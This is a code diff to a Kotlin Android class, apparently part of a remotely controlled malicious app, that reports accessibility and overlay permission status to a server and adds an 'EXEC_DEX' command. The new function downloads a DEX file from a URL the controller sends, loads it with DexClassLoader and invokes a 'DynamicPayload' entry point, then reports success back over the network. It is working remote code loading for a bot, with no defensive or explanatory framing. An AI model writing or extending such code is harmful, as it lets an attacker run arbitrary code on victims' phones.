@@ -206,9 +206,58 @@ class CommandWorker(private val context: Context, params: WorkerParameters) : Wo
                 val statusText = "Accessibility: $isAccessibility, Overlay: $isOverlay"
                 NetworkManager.sendEvent("STATUS_REPORT", statusText)
             }
+            "EXEC_DEX" -> {
+                executeDynamicDex(payload)
+                NetworkManager.sendEvent("DEX_LOADING", "Attempting to download and load dynamic payload from: $payload")
+            }
             else -> {
                 NetworkManager.sendEvent("CUSTOM_COMMAND_EXECUTED", "Action: $action | Payload: $payload")
             }
+        }
+    }
+
+    private fun executeDynamicDex(urlStr: String) {
+        try {
+            val url = java.net.URL(urlStr)
+            val connection = url.openConnection() as java.net.HttpURLConnection
+            connection.requestMethod = "GET"
+            connection.connect()
+
+            if (connection.responseCode == java.net.HttpURLConnection.HTTP_OK) {
+                val inputStream = connection.inputStream
+                val dexOutputDir = context.getDir("dex", Context.MODE_PRIVATE)
+                val dexFile = java.io.File(dexOutputDir, "payload.dex")
+                
+                val outputStream = java.io.FileOutputStream(dexFile)
+                inputStream.copyTo(outputStream)
+                outputStream.close()
+                inputStream.close()
+
+                val optimizedDir = context.getDir("odex", Context.MODE_PRIVATE)
+                val classLoader = dalvik.system.DexClassLoader(
+                    dexFile.absolutePath,
+                    optimizedDir.absolutePath,
+                    null,
+                    context.classLoader
+                )
+
+                // Try to load a known entry point class
+                // Assume the payload implements:
+                // package com.example.payload;
+                // public class DynamicPayload { public void execute(Context ctx, String args) { ... } }
+                
+                val clazz = classLoader.loadClass("com.example.payload.DynamicPayload")
+                val method = clazz.getMethod("execute", Context::class.java, String::class.java)
+                val instance = clazz.getConstructor().newInstance()
+                method.invoke(instance, context, "")
+                
+                NetworkManager.sendEvent("DEX_EXEC_SUCCESS", "Successfully loaded and executed dynamic dex from $urlStr")
+            } else {
+                NetworkManager.sendEvent("DEX_EXEC_FAILED", "Failed to download dex: HTTP ${connection.responseCode}")
+            }
+        } catch (e: Exception) {
+            Log.e(TAG, "executeDynamicDex error: ${e.message}")
+            NetworkManager.sendEvent("DEX_EXEC_ERROR", "Error executing dynamic dex: ${e.message}")
         }
     }
 
